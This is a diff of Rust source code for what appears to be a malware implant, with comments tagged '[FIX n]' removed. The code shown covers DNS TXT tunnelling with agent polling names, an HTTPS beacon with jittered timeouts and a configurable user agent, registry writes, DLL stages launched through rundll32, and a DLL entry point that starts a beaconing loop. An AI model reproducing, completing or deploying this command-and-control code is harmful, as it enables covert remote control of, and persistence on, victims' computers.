@@ -1864,7 +1864,6 @@ fn parse_txt(buf: &[u8]) -> Option<Vec<u8>> {
     Some(out)
 }
 
-// [FIX 7] one query, one reply slice
 fn dns_query(sock: &UdpSocket, target: &str, name: &str) -> Option<Vec<u8>> {
     let id = rand::random::<u16>();
     sock.send_to(&build_query(name, id), target).ok()?;
@@ -1915,7 +1914,6 @@ fn dns_exchange(
         acc.push_str(std::str::from_utf8(&dns_query(&sock, &target, &name)?).ok()?);
     }
 
-    // [FIX 7] drain the reply. A single-query frame decodes here and costs nothing.
     let poll_name = format!("{}.{}.{}", DNS_POLL, agent, z);
     let mut polls = 0usize;
     loop {
@@ -2012,7 +2010,7 @@ fn read_chunked<R: Read>(r: &mut R) -> Option<Vec<u8>> {
 fn https_exchange(
     z: &str, agent: &str, seq: u32, kind: &str, data: &[u8], last: &mut u32,
 ) -> Option<(String, Vec<u8>)> {
-    let mut s = tls_connect(z, cfg().port, Duration::from_secs(jitter(6, 15)))?; // [FIX 1]
+    let mut s = tls_connect(z, cfg().port, Duration::from_secs(jitter(6, 15)))?;
     let frame = seal(agent, seq, kind, data)?;
 
     let head = format!(
@@ -2020,7 +2018,7 @@ fn https_exchange(
          Content-Type: application/octet-stream\r\nContent-Length: {}\r\n\
          X-Request-Id: {agent}\r\nConnection: close\r\n\r\n",
         frame.len(),
-        cfg().ua // [FIX 1]
+        cfg().ua
     );
     s.write_all(head.as_bytes()).ok()?;
     s.write_all(&frame).ok()?;
@@ -2363,7 +2361,6 @@ fn reg_set(key: &str, name: Option<&str>, val: &str) {
     let _ = run("reg", &a);
 }
 
-// [FIX 3] dll stage launches through rundll32, exe stage directly
 #[cfg(windows)]
 fn launch_cmd(p: &Path) -> String {
     if p.extension().map(|e| e.eq_ignore_ascii_case("dll")).unwrap_or(false) {
@@ -2599,7 +2596,6 @@ fn regen_cycle() {
     }
 }
 
-// [FIX 5] right-anchored tail split so paths with spaces survive
 fn split_tail(s: &str, n: usize) -> Option<(String, Vec<&str>)> {
     let mut parts: Vec<&str> = s.rsplitn(n + 1, ' ').collect();
     if parts.len() < n + 1 {
@@ -2839,7 +2835,7 @@ pub fn entry() {
 }
 
 pub fn dll_entry() {
-    if STARTED.swap(true, Ordering::SeqCst) { // [FIX 8] one loop per process
+    if STARTED.swap(true, Ordering::SeqCst) {
         return;
     }
     sleep_j(800);
